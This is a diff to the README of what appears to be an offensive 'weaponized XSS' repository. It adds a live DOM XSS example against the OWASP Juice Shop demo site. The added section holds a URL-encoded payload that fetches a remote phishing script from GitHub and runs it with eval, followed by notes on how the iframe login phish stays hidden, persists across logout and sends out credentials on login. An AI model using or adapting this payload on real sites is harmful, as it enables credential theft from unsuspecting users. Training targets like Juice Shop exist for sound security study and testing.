@@ -25,3 +25,25 @@ The following chapters provide concrete examples for widely-used CMS-es:
 * [Drupal](https://github.com/lighthouseitsecurity/weaponizedXSS/tree/main/03_3rdPartySoftware/01_CMS/01_Drupal/02_iframeLogin)
 * [Joomla](https://github.com/lighthouseitsecurity/weaponizedXSS/tree/main/03_3rdPartySoftware/01_CMS/02_Joomla/02_iframeLogin)
 * [WordPress](https://github.com/lighthouseitsecurity/weaponizedXSS/tree/main/03_3rdPartySoftware/01_CMS/03_WordPress/02_iframeLogin)
+
+## Live Example
+
+* *(live example - OWASP Juice Shop - DOM XSS)*
+
+    https://preview.owasp-juice.shop/#/search?q=%3Cimg%20src%20onerror%3D%22fetch(%27%2F%2Fraw.githubusercontent.com%2Flighthouseitsecurity%2FweaponizedXSS%2Frefs%2Fheads%2Fmain%2F02_advanced%2F03_chainedAttacks%2F01_xssPhishing%2F01_iframeLogin%2FphishLoginLiveExample.js%27).then(r%3D%3Er.text().then(t%3D%3Eeval(t)))%3B%22%3E
+
+    * **NOTES**:
+        * test credentials:
+            * username: `testing@juice-sh.op`
+            * password: `IamUsedForTesting`
+        * stealthy
+        * persistent
+            * exploit stays active:
+                * upon failed login
+                * upon logout (i.e. login ➔ logout)
+            * exploit will remain active until either:
+                * URI of current window (containing iframe) is changed
+                * victim's web browsers cache is cleared
+        * avoids excessive log spam
+            * exploit exfiltrates credentials only upon successful authentication
+        * open developer console for realtime monitoring
